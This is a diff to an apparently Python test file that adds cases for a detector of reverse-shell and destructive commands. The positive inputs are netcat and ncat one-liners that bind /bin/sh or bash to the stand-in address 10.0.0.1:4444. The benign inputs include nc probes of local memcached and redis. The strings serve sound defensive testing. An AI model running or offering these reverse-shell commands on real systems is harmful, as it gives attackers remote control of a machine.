@@ -537,6 +537,11 @@ async def test_destructive_shell_detected(text: str, patch_central_database):
         "nc -e <program> 10.0.0.1 4444",
         'ncat --exec "/bin/bash -i" 10.0.0.1 4444',
         r"nc -e C:\Windows\System32\cmd.exe 10.0.0.1 4444",
+        "nc -e ${SHELL} 10.0.0.1 4444",
+        "nc -e </path/to/shell> <ip> <port>",
+        'os.system(f"nc {ip} {port} -e {shell}")',
+        r'{"command": "nc -e \"/bin/sh\" 10.0.0.1 4444"}',
+        "ncat 10.0.0.1 4444 --sh-exec 'exec bash -i'",
         # The program may be attached to the option.
         "nc -ebash 10.0.0.1 4444",
         "nc 10.0.0.1 4444 -ebash",
@@ -665,6 +670,8 @@ async def test_env_var_exfiltration_detected(text: str, patch_central_database):
         "Run nc -zv example.com 22. You can also ping -c 4 example.com.",
         "nc example.com 80 <<< $(echo -e 'GET / HTTP/1.0')",
         "nc example.com 80 < <(echo -e 'GET / HTTP/1.0')",
+        r'nc localhost 11211 <<< $(echo -e "stats\nquit")',
+        r"nc -w 2 localhost 6379 <<< $(echo -e 'PING\r\n')",
         "Use nc instead of ping -c 4 example.com when ICMP is blocked.",
         # Naming the option, as a refusal may, runs nothing.
         "I can't help with creating a reverse shell using netcat with the -e flag.",
@@ -678,6 +685,7 @@ async def test_env_var_exfiltration_detected(text: str, patch_central_database):
         "nc -l 9000 | shasum",
         "| nc | bash |",
         "| Netcat (nc) | Bash |",
+        "| alpine | nc (BusyBox) | sh |",
         "| nc -zv example.com 443 | PowerShell Test-NetConnection example.com -Port 443 |",
         # Letters attached to an option that takes an argument are that argument, not flags.
         "nc -xlocalhost:1080 example.com 80",
